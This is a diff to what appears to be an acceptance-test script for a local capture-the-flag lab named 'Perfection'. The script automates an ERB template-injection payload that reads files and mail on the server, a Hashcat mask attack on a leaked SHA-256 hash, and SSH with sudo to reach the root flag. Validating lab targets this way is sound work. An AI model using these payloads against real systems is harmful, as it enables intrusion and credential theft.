@@ -13,6 +13,9 @@ from urllib.request import Request, urlopen
 ROOT = Path(__file__).resolve().parents[3]
 BASE = os.environ.get("PERFECTION_BASE", "http://127.0.0.1:18080").rstrip("/")
 SSH_PORT = os.environ.get("PERFECTION_SSH_PORT", "10022")
+CHALLENGE_MODE = os.environ.get("PERFECTION_MODE", "linux")
+if CHALLENGE_MODE not in {"web", "linux"}:
+    raise SystemExit("PERFECTION_MODE must be web or linux")
 USER_FLAG = (ROOT / "labs/perfection/flags/user.txt").read_text(encoding="utf-8").strip()
 ROOT_FLAG = (ROOT / "labs/perfection/flags/root.txt").read_text(encoding="utf-8").strip()
 FLAG_RE = re.compile(r"TTP\{[a-z2-7]{16}\}")
@@ -102,7 +105,10 @@ def main() -> None:
 
     user_response = ssti("File.read('/home/susan/user.txt').strip")
     assert USER_FLAG in user_response, "HTTP SSTI did not return the exact User Flag"
-    print("PASS: newline-bypassed ERB SSTI returned the exact User Flag over HTTP")
+    print("PASS: newline-bypassed ERB SSTI returned the exact User Flag over HTTP", flush=True)
+    if CHALLENGE_MODE == "web":
+        print("ACCEPTANCE PASS: Weighted Grades completed from a clean target", flush=True)
+        return
 
     mail = ssti("File.read('/var/mail/susan')")
     assert "firstname backwards" in mail
@@ -117,8 +123,8 @@ def main() -> None:
     assert match, "SSTI did not disclose Susan's SHA-256 hash"
     target_hash = match.group(0)
 
-    # Real Hashcat SHA-256 mask attack. The deterministic CI hash uses a
-    # short valid integer in the original policy range to keep CPU CI fast.
+    # Real Hashcat SHA-256 mask attack against the original published
+    # Susan hash. Incremental mode covers the full one-to-nine digit policy.
     hash_file = Path("/tmp/perfection-susan.hash")
     output_file = Path("/tmp/perfection-cracked.txt")
     hash_file.write_text(target_hash + "\n", encoding="ascii")
@@ -133,7 +139,7 @@ def main() -> None:
                 "susan_nasus_?d?d?d?d?d?d?d?d?d",
             ],
             check=True,
-            timeout=120,
+            timeout=1200,
             stdout=subprocess.PIPE,
             stderr=subprocess.STDOUT,
             text=True,
@@ -156,7 +162,8 @@ def main() -> None:
         input_text=password + "\n",
     )
     assert actual_root == ROOT_FLAG and FLAG_RE.fullmatch(actual_root)
-    print("PASS: recovered password authenticated over SSH and sudo returned the exact Root Flag")
+    print("PASS: recovered password authenticated over SSH and sudo returned the exact Root Flag", flush=True)
+    print("ACCEPTANCE PASS: From Susan to Root completed from a clean target", flush=True)
 
 
 if __name__ == "__main__":
